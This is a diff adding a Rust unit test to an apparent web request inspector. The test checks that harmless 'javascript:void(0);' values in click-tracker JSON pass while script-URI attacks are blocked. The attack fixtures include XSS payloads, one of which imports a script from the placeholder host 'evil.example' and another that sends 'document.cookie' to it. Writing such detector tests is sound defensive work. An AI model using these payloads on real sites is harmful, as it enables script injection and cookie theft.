@@ -157,6 +157,48 @@ fn quote_tautology_needs_whole_words_and_sql_operands() {
     }
 }
 
+/// `javascript:void(0);` as a JSON string or a quoted attribute (a click tracker records the
+/// clicked button's link as `"destination":"javascript:void(0);"`) and `void('0')` run
+/// nothing; script after the URI, or a quote that didn't open it, still blocks.
+#[test]
+fn void_script_uri_closed_by_its_own_quote_runs_nothing() {
+    let w = Inspector::new();
+    for attack in [
+        "javascript:void(0);\"x\"",
+        "javascript:void(0);'<b>x</b>'",
+        "\"javascript:void(0);\"+import('//evil.example/x.js')+\"",
+        "\"javascript:void(0);fetch('//evil.example/'+document.cookie)\"",
+        "'javascript:void(0);\"'",
+        "\"javascript:void(alert(1));\"",
+        "\"javascript:void('x'+alert(1));\"",
+        "\"javascript:void('\\\\');alert(1)//');\"",
+        "{\"a\":\"javascript:void(0);\",\"b\":\"javascript:alert(1)\"}",
+        "javascript:void('0');alert(1)",
+    ] {
+        let s = score(&w, "query:q", attack);
+        assert!(s >= BLOCK, "{attack:?} scored {s}");
+    }
+    let button = |dest: &str| {
+        format!(
+            "{{\"classlist\":\"btn btn-primary add-to-cart\",\"destination\":\"{dest}\",\"id\":\"cart-btn\",\"imageurl\":\"\",\"innertext\":\"Add to cart\",\"numchildbuttons\":0,\"tag\":\"a\",\"type\":null,\"name\":\"\"}}"
+        )
+    };
+    for (location, v) in [
+        ("query:cd[buttonFeatures]", button("javascript:void(0);")),
+        ("body:cd[buttonFeatures]", button("javascript:void(0); ")),
+        ("query:cd[buttonFeatures]", button("javascript:void('0');")),
+        ("query:oid", "javascript:void('0');".to_string()),
+        ("query:oid", "javascript:void(\"\")".to_string()),
+        (
+            "json.links",
+            "[\"javascript:void(0);\",\"/cart\",'javascript:void(0);']".to_string(),
+        ),
+    ] {
+        let s = score(&w, location, &v);
+        assert!(s < BLOCK, "{location} {v:?} scored {s}");
+    }
+}
+
 /// GraphQL queries, delimited lists, beacons and stack traces.
 #[test]
 fn shell_lookalikes_stay_below_block() {
